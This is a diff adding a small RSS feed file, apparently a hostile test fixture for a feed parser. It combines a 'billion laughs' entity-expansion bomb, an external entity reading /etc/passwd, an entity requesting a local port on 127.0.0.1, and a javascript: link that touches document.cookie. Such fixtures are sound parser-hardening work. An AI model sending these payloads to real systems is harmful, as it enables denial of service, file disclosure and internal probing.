@@ -1,0 +1,19 @@
+<?xml version="1.0"?>
+<!DOCTYPE rss [
+  <!ENTITY a "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa">
+  <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">
+  <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">
+  <!ENTITY d "&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;">
+  <!ENTITY e "&d;&d;&d;&d;&d;&d;&d;&d;&d;&d;">
+  <!ENTITY f "&e;&e;&e;&e;&e;&e;&e;&e;&e;&e;">
+  <!ENTITY g "&f;&f;&f;&f;&f;&f;&f;&f;&f;&f;">
+  <!ENTITY h "&g;&g;&g;&g;&g;&g;&g;&g;&g;&g;">
+  <!ENTITY i "&h;&h;&h;&h;&h;&h;&h;&h;&h;&h;">
+  <!ENTITY datei SYSTEM "file:///etc/passwd">
+  <!ENTITY netz SYSTEM "http://127.0.0.1:9/geheim">
+]>
+<rss version="2.0"><channel><title>Bombe &i;</title>
+<item><title>Datei &datei; Netz &netz;</title><link>javascript:alert(document.cookie)</link><guid>x1</guid>
+<description>&i;</description></item>
+<item><title>Datei-Link</title><link>file:///etc/passwd</link><guid>x2</guid></item>
+</channel></rss>
